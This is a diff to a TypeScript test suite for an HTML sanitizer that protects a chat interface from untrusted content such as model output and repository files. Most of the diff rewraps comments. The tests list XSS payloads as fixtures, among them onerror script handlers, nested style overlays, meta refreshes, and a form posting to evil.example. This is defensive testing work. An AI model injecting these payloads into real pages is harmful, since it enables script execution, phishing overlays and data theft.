@@ -3,9 +3,9 @@ import DOMPurify from 'dompurify';
 import { sanitizeHTML, markdownToSafeHTML, svgImageMarkup } from '../sanitize';
 import { htmlHazards as hazards } from './html-hazards';
 
-/** The payload classes this app must survive, collected from untrusted sources:
- * an LLM's own text, tool output over an untrusted repository, a repository's
- * README or diff, an agent manifest, and language-server hover documentation. */
+/** PAYLOADS are the payload classes this app must survive. They come from untrusted sources: an LLM's
+ * own text, tool output over an untrusted repository, a repository's README or diff, an agent manifest,
+ * and language-server hover documentation. */
 const PAYLOADS = [
     '<img src=x onerror=alert(1)>',
     '<svg><script>alert(1)</script></svg>',
@@ -18,10 +18,9 @@ const PAYLOADS = [
     '<base href="https://evil.example">',
     '<link rel=stylesheet href="https://evil.example/x.css">',
     '<style>body{background:url(https://evil.example/?c=1)}</style>',
-    // A bare `<style>` is what DOMPurify's own defaults already refuse; every shape below
-    // is one it keeps, because the element is nested in something. `marked` puts block
-    // HTML in a container on the way through, so these are the shapes markdown actually
-    // delivers — and the reason the bare shape alone proves nothing.
+    // DOMPurify's own defaults already refuse a bare `<style>`; every shape below is one it keeps,
+    // because the element is nested in something. `marked` puts block HTML in a container on the way
+    // through, so these are the shapes markdown delivers, and the bare shape alone proves nothing.
     '<div><style>#app{display:none}</style></div>',
     '<p>x</p><span><style>button{opacity:0}</style></span>',
     '<table><style>td{border:0}</style><tr><td>x</td></tr></table>',
@@ -30,8 +29,8 @@ const PAYLOADS = [
     '<xmp><img src=x onerror=alert(1)></xmp>',
     '<noembed><img src=x onerror=alert(1)></noembed>',
     '<select><option><style></option></select><img src=x onerror=alert(1)>',
-    // Navigation without a script: a refresh directive and URI attributes a link is not
-    // required to use.
+    // Navigation without a script: a refresh directive, and URI attributes a link is not required
+    // to use.
     '<meta http-equiv="refresh" content="0; url=https://evil.example">',
     '<div><meta http-equiv="refresh" content="0;url=//evil.example"></div>',
     '<img srcset="javascript:alert(1)">',
@@ -81,11 +80,10 @@ describe('sanitizeHTML', () => {
         expect(hazards(sanitizeHTML('<p>ok</p><img src=x onerror=alert(1)>', ['script']))).toEqual([]);
     });
 
-    // Control case: the refusal above is this module's config, not DOMPurify's
-    // default. Left unguarded, the overlay markup below passes straight through,
-    // so a change that drops FORBID_ATTR fails here rather than quietly reopening
-    // the hole. (Same shape as backend/sandbox/hostenv_test.go: the assertion is
-    // written against the leak, so it cannot pass by accident.)
+    // Control case: the refusal above is this module's config, not DOMPurify's default. Left
+    // unguarded, the overlay markup passes straight through, so a change that drops FORBID_ATTR fails
+    // here rather than reopening the hole. The assertion is written against the leak, so it cannot pass
+    // by accident.
     it('is not vacuous — DOMPurify’s defaults do keep style', () => {
         const overlay = '<p style="position:fixed;inset:0">click here to continue</p>';
         expect(DOMPurify.sanitize(overlay)).toBe(overlay);
@@ -93,9 +91,9 @@ describe('sanitizeHTML', () => {
         expect(hazards(sanitizeHTML(overlay))).toEqual([]);
     });
 
-    // The second refusal, held the same way: DOMPurify keeps a form element whole, and
-    // `marked` passes an inline one through from a paragraph, so a model or a repository
-    // can otherwise leave a live input + button inside a chat bubble.
+    // The second refusal, held the same way: DOMPurify keeps a form element whole, and `marked`
+    // passes an inline one through from a paragraph, so a model or a repository can otherwise leave a
+    // live input and button inside a chat bubble.
     it('refuses a form — DOMPurify’s defaults keep it', () => {
         const form = '<form action="https://evil.example"><input name="t"><button>Go</button></form>';
         expect(DOMPurify.sanitize(form)).toContain('<form');
@@ -105,10 +103,9 @@ describe('sanitizeHTML', () => {
         expect(out).toContain('Go');
     });
 
-    // The `<style>` refusal, held the same way — and this one is not a guess about the
-    // library. Its defaults drop a **bare** `<style>` and keep one nested in anything, so
-    // a suite written against the bare shape alone stays green with the hole wide open,
-    // which is exactly what this file did until the nested shapes were measured.
+    // The `<style>` refusal, held the same way. DOMPurify's defaults drop a **bare** `<style>` and
+    // keep one nested in anything, so a suite written against the bare shape alone stays green with the
+    // hole open — which is why the nested shapes are here too.
     it('refuses a style element — DOMPurify’s defaults keep it when it is nested', () => {
         const nested = '<div><style>#app{display:none}</style></div>';
         expect(DOMPurify.sanitize(nested)).toContain('<style');   // the leak, on the pinned version
@@ -119,8 +116,8 @@ describe('sanitizeHTML', () => {
     });
 
     it('refuses a stylesheet an SVG carries inside itself', () => {
-        // The shape a real icon file shipped until this refusal landed, so this is also
-        // the check that an icon cannot smuggle a page-wide rule into the document.
+        // The check that an icon cannot smuggle a page-wide rule into the document: the payload is
+        // the shape a real icon file ships.
         const svg = '<svg xmlns="http://www.w3.org/2000/svg"><style><![CDATA[.B{fill-opacity:0}]]></style><path d="M1 1"/></svg>';
         const out = sanitizeHTML(svg);
         expect(out).not.toMatch(/<style|fill-opacity:0/i);
@@ -128,9 +125,9 @@ describe('sanitizeHTML', () => {
     });
 
     it('keeps the disabled checkbox `marked` emits for a task list', () => {
-        // The accepted cost of refusing `form` and not `input`: GitHub-style task lists
-        // are `<li><input disabled type=checkbox>` and are ordinary model output. A
-        // checkbox with no form to submit is decoration, not a channel.
+        // The accepted cost of refusing `form` and not `input`: GitHub-style task lists are
+        // `<li><input disabled type=checkbox>` and are ordinary model output. A checkbox with no form
+        // to submit carries nothing.
         const html = markdownToSafeHTML('- [ ] first\n- [x] second');
         expect(html).toContain('type="checkbox"');
         expect(hazards(html)).toEqual([]);
@@ -258,8 +255,8 @@ describe('markdownToSafeHTML', () => {
     });
 
     it.each(PAYLOADS)('sanitizes what a markdown block carries: %s', (payload) => {
-        // Control: unrendered, a payload is escaped text in a code block, and "no hazards"
-        // would be true of markup nobody parsed.
+        // Control: unrendered, a payload is escaped text in a code block, and "no hazards" would be
+        // true of markup nobody parsed.
         const html = markdownToSafeHTML(['```markdown', payload, '```'].join('\n'));
         expect(html).not.toContain('<pre');
         expect(hazards(html)).toEqual([]);
@@ -344,8 +341,8 @@ describe('markdownToSafeHTML', () => {
 });
 
 describe('the hazard scanner itself', () => {
-    // Fed to the scanner un-sanitized: "no hazards found" is also what a scanner that went
-    // blind prints.
+    // Fed to the scanner un-sanitized: "no hazards found" is also what a scanner that reads nothing
+    // prints.
     it.each([
         ['a refresh directive', '<div><meta http-equiv="refresh" content="0;url=//evil.example"></div>'],
         ['a scheme in srcset', '<img srcset="javascript:alert(1)">'],
@@ -370,7 +367,7 @@ describe('the hazard scanner itself', () => {
 });
 
 describe('svgImageMarkup — an SVG document headed for an <img>', () => {
-    /** Styles are what this path exists for — they apply to the image's own document — so only the
+    /** svgImageMarkup exists for styles — they apply to the image's own document — so only the
      * executable half of the hazard list is asserted here. */
     const executable = (markup: string) =>
         hazards(markup).filter((h) => !h.startsWith('style=') && !h.startsWith('stylesheet '));
